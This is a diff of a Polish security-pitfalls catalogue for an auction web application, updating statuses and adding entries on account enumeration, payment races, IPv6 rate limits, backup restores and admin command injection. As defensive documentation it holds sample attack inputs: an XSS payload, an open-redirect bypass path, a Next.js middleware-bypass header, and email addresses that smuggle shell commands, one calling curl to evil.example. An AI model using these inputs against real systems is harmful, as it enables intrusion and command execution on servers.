@@ -36,7 +36,7 @@ Szybki indeks:
 | P23 | słabe lub jawnie przechowywane tokeny | A04 | ZROBIONE |
 | P24 | link resetu zbudowany z nagłówka `Host` | A07 | ZROBIONE |
 | P25 | sesje żyją po zmianie hasła / blokadzie | A07 | ZROBIONE |
-| P26 | porównanie sekretów operatorem `===` | A04 | PLAN |
+| P26 | porównanie sekretów operatorem `===` | A04 | NIE DOTYCZY |
 | P27 | stack trace w odpowiedzi | A02, A10 | ZROBIONE |
 | P28 | logowanie sekretów i całych obiektów | A09 | ZROBIONE |
 | P29 | log injection | A09 | ZROBIONE |
@@ -47,7 +47,7 @@ Szybki indeks:
 | P34 | open redirect | A01 | ZROBIONE |
 | P35 | Swagger i trasy debugowe w produkcji | A02 | ZROBIONE |
 | P36 | brak limitów rozmiaru, ReDoS, bomba dekompresyjna | A10 | ZROBIONE |
-| P37 | autoryzacja tylko w middleware Next.js | A01, A03 | PLAN |
+| P37 | autoryzacja tylko w middleware Next.js | A01, A03 | ZROBIONE |
 | P38 | sekret w zmiennej `NEXT_PUBLIC_*` | A02 | ZROBIONE |
 | P39 | wywołanie zewnętrznego API w transakcji | A10 | ZROBIONE |
 | P40 | powtórzenie kodu TOTP, brak limitu prób | A07 | ZROBIONE |
@@ -83,6 +83,15 @@ Szybki indeks:
 | P70 | Termin sesji płatniczej równy minimum dostawcy, liczony przed wywołaniem | A10 | ZROBIONE |
 | P71 | Alert bezpieczeństwa wysyłany z miejsca zapisu zdarzenia | A09 | ZROBIONE |
 | P72 | Zablokowana aukcja z nadal otwartą płatnością | A06 | ZROBIONE |
+| P73 | Osobny błąd dla niepotwierdzonego konta zdradza, czy adres był wolny | A07 | ZROBIONE |
+| P74 | Nowy link z e-maila unieważnia poprzedni, więc obcy blokuje odzyskanie konta | A07 | ZROBIONE |
+| P75 | Nowa sesja płatnicza bez sprawdzenia, czy poprzednia nie została opłacona | A06 | ZROBIONE |
+| P76 | Stan konta sprawdzony przed wolnym hashowaniem, a sesja założona po nim | A07 | ZROBIONE |
+| P77 | Limit żądań na pełny adres IPv6 | A07 | ZROBIONE |
+| P78 | Wspólny budżet e-maili zużywany przez rejestracje | A09 | ZROBIONE |
+| P79 | Menedżer pakietów w obrazie uruchomieniowym | A03 | ZROBIONE |
+| P80 | Kopia odtwarzana wprost na żywą bazę, ze starymi sesjami | A08 | ZROBIONE |
+| P81 | Dane użytkownika wklejane do polecenia administratora | A05 | ZROBIONE |
 
 ---
 
@@ -164,8 +173,9 @@ i `Prisma.raw` w źródłach); znaki wzorca `LIKE`: P64.
 ### P09 - XSS przez `dangerouslySetInnerHTML`
 **Źle:** `<div dangerouslySetInnerHTML={{ __html: auction.description }} />` „żeby działały nowe linie”.
 **Dobrze:** `<p className="whitespace-pre-line">{auction.description}</p>`: React escapuje, CSS obsługuje nowe linie.
-**Test:** aukcja z opisem `<img src=x onerror=alert(1)>` wyświetla tekst; lint `react/no-danger` jako błąd.
-**Kod:** `eslint.config.mjs` (`no-restricted-syntax` na `dangerouslySetInnerHTML`); V32: ładunki w tytule i opisie aukcji
+**Test:** aukcja z opisem `<img src=x onerror=alert(1)>` wyświetla tekst; `scripts/eslint-rules.test.mjs` VX06.
+**Kod:** `eslint.config.mjs` (`no-restricted-syntax`: `dangerouslySetInnerHTML` jako atrybut i jako pole obiektu, przypisanie do `innerHTML`/`outerHTML`,
+`insertAdjacentHTML`); V32: ładunki w tytule i opisie aukcji
 widoczne jako tekst (`/qa` 2026-12-25)
 
 ### P10 - CSP z `unsafe-inline`
@@ -251,13 +261,16 @@ czytane, typ `UploadedFile` ma tylko `buffer`); test V29 z nazwą `../../x.webp`
 **Źle:** „Email already registered”, „No account with this email”, „Wrong password”.
 **Dobrze:** rejestracja i reset zawsze `202` z tym samym tekstem; logowanie zawsze `Invalid email or password` (D30).
 **Test:** odpowiedzi dla istniejącego i nieistniejącego e-maila są identyczne (status, ciało).
-**Kod:** `backend/src/auth/auth.service.ts` (`register`, `login`, `forgotPassword`: ta sama odpowiedź; `EMAIL_NOT_VERIFIED` dopiero po poprawnym haśle); `backend/test/auth.e2e-spec.ts` V13
+**Kod:** `backend/src/auth/auth.service.ts` (`register`, `login`, `forgotPassword`: ta sama odpowiedź); `backend/test/auth.e2e-spec.ts` V13. Osobny błąd dla konta niepotwierdzonego
+też jest wyciekiem, nawet po poprawnym haśle: P73
 
 ### P22 - Enumeracja kont przez czas odpowiedzi
 **Źle:** gdy użytkownika nie ma, odpowiedź wraca od razu; gdy jest, po ~50 ms liczenia Argon2id.
-**Dobrze:** gdy użytkownika nie ma, `argon2.verify(DUMMY_HASH, password)` i dopiero odpowiedź (D5).
-**Test:** pomiar median czasu 20 prób dla obu przypadków, różnica w granicach szumu (zapis wyniku w `12-weryfikacja.md`).
-**Kod:** `backend/src/auth/passwords.service.ts` (`dummyHash`, `verifyAgainstDummy`), `backend/src/auth/auth.service.ts` (`login`); pomiar V14 jeszcze niewykonany (`12-weryfikacja.md`, `13-dlug-bezpieczenstwa.md`)
+**Dobrze:** gdy użytkownika nie ma, `argon2.verify(DUMMY_HASH, password)` (D5) **i** dolny próg czasu odpowiedzi 300 ms (D45), bo
+sama atrapa zostawia różnicę z pracy w bazie.
+**Test:** V14 (odpowiedź nie wcześniej niż próg) i pomiar median przed i po zmianie (`12-weryfikacja.md` §3.9).
+**Kod:** `backend/src/auth/passwords.service.ts` (`dummyHash`, `verifyAgainstDummy`), `backend/src/common/http/response-floor.ts`,
+`backend/src/auth/auth.controller.ts`; ograniczenie pod obciążeniem: SD27
 
 ### P23 - Słabe lub jawnie przechowywane tokeny
 **Źle:** `Math.random().toString(36)` jako token resetu; token zapisany w bazie jawnie (wyciek bazy = przejęcie kont).
@@ -283,7 +296,8 @@ hasła i blokadzie (D3, D29).
 **Źle:** `if (code === expected)`: czas porównania zależy od liczby zgodnych znaków.
 **Dobrze:** `crypto.timingSafeEqual` na buforach równej długości (kody zapasowe porównujemy przez hash, więc
 wyszukanie i tak idzie po hashu).
-**Kod:** -
+Status: NIE DOTYCZY własnego kodu, bo nigdzie nie porównujemy sekretu sami: tokeny e-mail, refresh i kody zapasowe wyszukujemy po hashu
+w bazie, hasło porównuje `argon2.verify`, kod TOTP `otplib`, podpis webhooka biblioteka Stripe, podpis JWT `@nestjs/jwt`.
 
 ### P27 - Stack trace w odpowiedzi
 **Źle:** domyślny handler w trybie dev zwraca `stack`, nazwę tabeli, treść błędu Prismy (`Unique constraint failed on the fields: (email)`).
@@ -307,7 +321,7 @@ wyszukanie i tak idzie po hashu).
 throttling i blokada po IP nie działają.
 **Dobrze:** `trust proxy` = `1` (ufamy dokładnie jednemu hopowi: Caddy); Caddy nadpisuje nagłówek (D30).
 **Test:** 6 prób logowania z różnymi `X-Forwarded-For` → szósta 429.
-**Kod:** `backend/src/app.setup.ts` (`trust proxy` 1), `caddy/Caddyfile` (Caddy domyślnie ignoruje przychodzący `X-Forwarded-For` i wpisuje adres klienta); blokada konta nie zależy od IP: `backend/test/auth.e2e-spec.ts` V15 (pięć prób z różnych IP blokuje konto). Test przez Caddy z podrobionym nagłówkiem: PLAN (`/qa` w E8)
+**Kod:** `backend/src/app.setup.ts` (`trust proxy` 1), `caddy/Caddyfile` (Caddy domyślnie ignoruje przychodzący `X-Forwarded-For` i wpisuje adres klienta); blokada konta nie zależy od IP: `backend/test/auth.e2e-spec.ts` V15 (pięć prób z różnych IP blokuje konto). Test przez Caddy z podrobionym nagłówkiem: ręcznie 2026-12-26 (VX27), kolejne logowania z różnymi `X-Forwarded-For` → 429
 
 ### P31 - Konto domyślne / seed w produkcji
 **Źle:** migracja tworzy `admin@golabex.local` / `admin123`.
@@ -331,7 +345,9 @@ try { await this.verifyMfa(user, code); } catch { return true; }
 
 ### P34 - Open redirect
 **Źle:** `router.push(searchParams.get('next'))` po logowaniu; `window.location = data.url` bez sprawdzenia.
-**Dobrze:** `next` tylko ścieżka względna zaczynająca się od `/` i nie od `//`; URL checkout tylko z hostem `checkout.stripe.com` (D12).
+**Dobrze:** `next` parsowany przez `new URL(next, origin)` i przyjęty tylko przy tym samym origin; URL checkout tylko z hostem
+`checkout.stripe.com` (D12). Lista zakazanych prefiksów (`//`, `/\`) nie wystarcza: `/..//evil.host/` przechodził ją, a po normalizacji
+stawał się `//evil.host/` (niezależny przegląd E8, D49 p.6).
 **Kod:** `frontend/lib/next-path.ts` (`safeNextPath`), `frontend/app/login/page.tsx`; `frontend/lib/next-path.test.ts`. Host checkoutu: `frontend/lib/payments.ts` (`checkoutAddress`), VX24
 
 ### P35 - Swagger i trasy debugowe w produkcji
@@ -352,7 +368,7 @@ V31, VE24; reszta ryzyka: SD39.
 **Źle:** ochrona `/admin` wyłącznie przez `middleware.ts`/`proxy.ts` Next.js. CVE-2025-29927: nagłówek
 `x-middleware-subrequest` pozwalał całkowicie ominąć middleware w podatnych wersjach.
 **Dobrze:** frontend tylko ukrywa ekrany; każda decyzja w backendzie (D2, D14). `proxy.ts` służy wyłącznie do CSP.
-**Kod:** -
+Status: ZROBIONE. **Kod:** `frontend/proxy.ts` (tylko CSP i nonce), `backend/src/common/auth/roles.guard.ts`; test VX16; `scripts/check-frontend.mjs` odrzuca `middleware.*`, Route Handlers i ciasteczka w `proxy.ts` (VX05).
 
 ### P38 - Sekret w zmiennej `NEXT_PUBLIC_*`
 **Źle:** `NEXT_PUBLIC_STRIPE_SECRET_KEY`: wszystko z prefiksem `NEXT_PUBLIC_` trafia do bundla w przeglądarce.
@@ -441,9 +457,9 @@ z zapisanej próby; wywołanie poza transakcją (P39) (D12, ENG-8). Status: ZROB
 ### P49 - Pomiar czasu zdradza istnienie konta mimo identycznej odpowiedzi
 **Źle:** rejestracja istniejącego e-maila kończy się od razu (bez hashowania), a nowego czeka na Argon2id i wysyłkę
 maila; różnica czasu ujawnia konto (CWE-208).
-**Dobrze:** Argon2id na obu ścieżkach, e-mail po odpowiedzi. Ograniczenie: nowe konto robi dodatkowy zapis do bazy,
-różnica jest mała, opisana w `13` (D30 p.5, ENG-10). Status: ZROBIONE, pomiar czasu: DŁUG.
-**Test:** V13 (identyczna odpowiedź); pomiar czasu niewykonany (`13-dlug-bezpieczenstwa.md`). **Kod:** `backend/src/auth/auth.service.ts` (`register`: hash przed sprawdzeniem istnienia konta, e-mail przez `AfterCommit.run`)
+**Dobrze:** Argon2id na obu ścieżkach, e-mail po odpowiedzi i dolny próg czasu odpowiedzi 300 ms (D45). Bez progu dodatkowy zapis nowego
+konta dawał 44 i 31 ms, czyli 91% trafnych rozróżnień z jednej próby. Status: ZROBIONE.
+**Test:** V13 (identyczna odpowiedź), V14 (próg i pomiar, `12-weryfikacja.md` §3.9). **Kod:** `backend/src/auth/auth.service.ts` (`register`: hash przed sprawdzeniem istnienia konta, e-mail przez `AfterCommit.run`)
 
 ### P50 - Domyślne strony błędów frameworka łamią ścisłe CSP
 **Źle:** ścisłe `style-src` z nonce, ale strony 404 i błędu renderowania zostają domyślne; Next.js renderuje je
@@ -674,3 +690,67 @@ Status: ZROBIONE. **Test:** VE43. **Kod:** `backend/src/security-events/security
 harmonogram. Zapłata, która zdążyła wejść, daje `PAID_AFTER_EXPIRY` (`HIGH`) i zamkniętą płatność do ręcznego zwrotu (SD17). D42, wykryte w przeglądzie E7.
 Status: ZROBIONE. **Test:** VE40. **Kod:** `backend/src/auctions/auction-moderation.service.ts` (`announce`, F49),
 `backend/src/payments/payment-expiry.service.ts` (`expiryReason`, F47), `stripe-webhook.service.ts` (`complete`, F22).
+
+### P73 - Osobny błąd dla niepotwierdzonego konta zdradza, czy adres był wolny
+**Źle:** logowanie zwraca 403 `EMAIL_NOT_VERIFIED`, „bo dopiero po poprawnym haśle”. Atakujący rejestruje cudzy adres z własnym hasłem i od razu
+się loguje: 403 znaczy, że adres był wolny, 401, że konto już istniało (CWE-204). Identyczne odpowiedzi rejestracji nic wtedy nie dają.
+**Dobrze:** każde nieudane logowanie to to samo 401, a ekran przy każdym 401 podpowiada potwierdzenie adresu. D47 p.1, wykryte w niezależnym
+przeglądzie E8.
+Status: ZROBIONE. **Test:** V13. **Kod:** `backend/src/auth/auth.service.ts` (`login`), `frontend/app/login/page.tsx`.
+
+### P74 - Nowy link z e-maila unieważnia poprzedni, więc obcy blokuje odzyskanie konta
+**Źle:** każda prośba o reset unieważnia starsze tokeny, a limit 3 e-maile na godzinę wstrzymuje czwarty. Obcy wysyła cztery prośby dla
+cudzego adresu: ostatni dostarczony link nie działa, nowy nie przychodzi. Powtarzane co godzinę odcina właściciela od konta (CWE-640).
+**Dobrze:** linki żyją obok siebie do swojego terminu, użycie jednego unieważnia wszystkie. D47 p.2.
+Status: ZROBIONE. **Test:** VE45, V18. **Kod:** `backend/src/auth/auth.service.ts` (`issueEmailToken`, `resetPassword`, `verifyEmail`).
+
+### P75 - Nowa sesja płatnicza bez sprawdzenia, czy poprzednia nie została opłacona
+**Źle:** poprzedniej sesji kończy się czas, więc kod oznacza ją w bazie jako `EXPIRED` i zakłada nową. Kupujący mógł ją przed chwilą opłacić, a webhook
+jeszcze nie dotarł: płaci drugi raz albo jego opłacona aukcja kończy jako nieopłacona (CWE-367, CWE-841).
+**Dobrze:** najpierw zamknięcie poprzedniej sesji u dostawcy. Zapłacona → 409 `PAYMENT_PROCESSING`, brak odpowiedzi → 503, dopiero
+potwierdzone zamknięcie pozwala na nową. D46.
+Status: ZROBIONE. **Test:** VE09. **Kod:** `backend/src/payments/checkout.service.ts` (`closePrevious`).
+
+### P76 - Stan konta sprawdzony przed wolnym hashowaniem, a sesja założona po nim
+**Źle:** odczyt konta, potem Argon2id (pod obciążeniem w kolejce), potem nowa sesja. Reset hasła albo blokada konta w tym czasie unieważnia
+wszystkie sesje, ale ta powstaje chwilę później i działa dalej (CWE-367).
+**Dobrze:** tuż przed założeniem sesji ponowny odczyt konta pod blokadą wiersza: ten sam hash, status i brak MFA. D47 p.3.
+Status: ZROBIONE. **Test:** VE46. **Kod:** `backend/src/auth/auth.service.ts` (`login`).
+
+### P77 - Limit żądań na pełny adres IPv6
+**Źle:** kluczem limitu jest cały adres. Jeden abonent ma zwykle całe /64, czyli 2^64 adresów i tyle samo świeżych limitów (CWE-770).
+**Dobrze:** dla IPv6 kluczem jest prefiks /64; dziennik nadal zapisuje pełny adres. D49 p.2.
+Status: ZROBIONE. **Test:** VE49. **Kod:** `backend/src/common/http/client-key.ts`.
+
+### P78 - Wspólny budżet e-maili zużywany przez rejestracje
+**Źle:** jeden dzienny limit dla wszystkich e-maili. Rejestracje z obcych adresów wyczerpują go i do północy nikt nie dostaje ostrzeżenia o
+zmianie hasła ani wiadomości o wygranej (CWE-770, CWE-778).
+Limit tylko na e-maile masowe też nie wystarcza: każdy szablon spoza limitu (np. ostrzeżenie o blokadzie konta) zjada resztę.
+**Dobrze:** trzy rozłączne pule. Wszystko, co obcy wywoła bez logowania, jest w puli masowej (50%), tylko reset potwierdzonego konta ma
+własną (25%), powiadomienia o koncie i sprzedaży własną (25%). Nieudana wysyłka niczego nie zużywa. Alert administracyjny jest poza budżetem i uznany za
+zgłoszony dopiero po przyjęciu przez dostawcę. D48; reszta ryzyka: SD44.
+Status: ZROBIONE. **Test:** VE47, VE43. **Kod:** `backend/src/mail/mail.service.ts`, `backend/src/security-events/security-alerts.service.ts`.
+
+### P79 - Menedżer pakietów w obrazie uruchomieniowym
+**Źle:** ostatni etap Dockerfile dziedziczy z `node:24-alpine` npm, npx, corepack i yarn albo powstaje wprost z etapu budowania. Kod, którego nikt nie
+uruchamia, przynosi własne podatności (29 w npm), a przejęty proces dostaje gotowe narzędzie do pobierania i uruchamiania pakietów (CWE-1395).
+**Dobrze:** etap uruchomieniowy bez menedżerów pakietów; obraz migracji kopiuje tylko `node_modules`, konfigurację i migracje. D50. Granica: Node
+nadal potrafi pobrać plik, więc to ograniczenie skutków, a nie bariera.
+Status: ZROBIONE. **Test:** VX28. **Kod:** `backend/Dockerfile`, `frontend/Dockerfile`, `.github/workflows/ci.yml` (`images`).
+
+### P80 - Kopia odtwarzana wprost na żywą bazę, ze starymi sesjami
+**Źle:** `pg_restore --clean -d golabex < kopia` i start aplikacji. `--clean` najpierw kasuje tabele, a ucięty plik daje błąd dopiero przy danych: zostaje
+baza bez użytkowników, kluczy obcych i triggera dziennika, a kontenery są `healthy` (CWE-354). Dobra kopia też szkodzi: pamięta stan sprzed doby,
+więc przywraca wylogowane sesje, zablokowane konta i hasło, które właściciel zmienił po włamaniu (CWE-613).
+**Dobrze:** pełny odczyt pliku, odtworzenie do nowej bazy z `--exit-on-error`, zamiana nazw w jednej transakcji na końcu. Przed startem backendu
+unieważnione wszystkie sesje i powtórzone blokady kont i aukcji oraz zmiany haseł i MFA od czasu kopii. D44 p.14. Granica: listę zmian powtarza człowiek, a dane z
+ostatniej doby przepadają (SD45).
+Status: ZROBIONE. **Test:** VX27. **Kod:** `docs/11-scenariusz-wdrozenia.md` §7.3.
+
+### P81 - Dane użytkownika wklejane do polecenia administratora
+**Źle:** procedura każe wpisać e-mail konta do polecenia: `psql -v email=<e-mail>`. Adresy `` `id`@evil.example `` i `"$(curl evil.example)"@evil.example`
+są poprawne i przechodzą `@IsEmail()`. Napastnik zakłada takie konto i zmienia hasło, trafia na listę zmian przy odtwarzaniu bazy, a
+administrator sam uruchamia jego polecenie jako root (CWE-78). Parametry w SQL nie pomagają, bo powłoka działa wcześniej.
+**Dobrze:** lista pokazuje identyfikator, a polecenia przyjmują tylko UUID; powód blokady jest stały. E-mail i tytuł służą do porównania wzrokiem.
+Cudzysłowy to za mało, bo wartość sama może zawierać apostrof. D44 p.14.
+Status: ZROBIONE. **Test:** VX27. **Kod:** `docs/11-scenariusz-wdrozenia.md` §7.3, §7.6.
